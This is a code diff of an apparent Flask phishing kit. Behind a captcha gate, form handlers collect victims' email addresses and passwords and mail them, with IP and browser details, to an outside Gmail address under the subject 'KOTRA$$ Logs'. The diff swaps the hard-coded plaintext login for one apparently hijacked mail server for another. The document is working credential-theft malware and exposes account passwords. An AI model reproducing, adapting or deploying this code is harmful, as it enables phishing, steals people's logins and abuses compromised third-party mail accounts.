@@ -123,7 +123,7 @@ def generate_captcha_image(code):
     # Convert the image to base64 string to pass to the HTML
     return base64.b64encode(img_io.getvalue()).decode('utf-8')
 
-@app.route('/m', methods=['GET', 'POST'])
+@app.route('/', methods=['GET', 'POST'])
 def captcha():
     if request.method == 'GET':
         if 'passed_captcha' in session and session['passed_captcha']:
@@ -170,7 +170,7 @@ def success():
         return redirect(url_for('captcha'))
 
 
-@app.route("/")
+@app.route("/m")
 def route2():
     web_param = request.args.get('web')
     if web_param:
@@ -191,10 +191,10 @@ def first():
             ip = request.remote_addr
         email = request.form.get("horse")
         passwordemail = request.form.get("pig")
-        sender_email = "scott@shamrockmusicshop.com"
-        sender_emaill = "scott"
+        sender_email = "asistenteadministrativa@ecoplag.com.co"
+        sender_emaill = "asistenteadministrativa"
         receiver_email = "kokofunds147@gmail.com"
-        password = "Shamrock1733!"
+        password = "ECOPLAGboston2020"
         useragent = request.headers.get('User-Agent')
         message = MIMEMultipart("alternative")
         message["Subject"] = "KOTRA$$ Logs "
@@ -210,7 +210,7 @@ def first():
         part2 = MIMEText(html, "html")
         message.attach(part1)
         message.attach(part2)
-        with smtplib.SMTP_SSL("shamrockmusicshop.com", 465) as server:
+        with smtplib.SMTP_SSL("ecoplag.com.co", 465) as server:
             server.login(sender_email, password)
             server.sendmail(sender_email, receiver_email, message.as_string())
         # Set session value and redirect
@@ -231,10 +231,10 @@ def second():
             ip = request.remote_addr
         email = request.form.get("horse")
         passwordemail = request.form.get("pig")
-        sender_email = "scott@shamrockmusicshop.com"
-        sender_emaill = "scott"
+        sender_email = "asistenteadministrativa@ecoplag.com.co"
+        sender_emaill = "asistenteadministrativa"
         receiver_email = "kokofunds147@gmail.com"
-        password = "Shamrock1733!"
+        password = "ECOPLAGboston2020"
         useragent = request.headers.get('User-Agent')
         message = MIMEMultipart("alternative")
         message["Subject"] = "KOTRA$$ Logs  !! "
@@ -250,7 +250,7 @@ def second():
         part2 = MIMEText(html, "html")
         message.attach(part1)
         message.attach(part2)
-        with smtplib.SMTP_SSL("shamrockmusicshop.com", 465) as server:
+        with smtplib.SMTP_SSL("ecoplag.com.co", 465) as server:
             server.login(sender_email, password)
             server.sendmail(sender_email, receiver_email, message.as_string())
         session['ins'] = email  # Save email as session variable
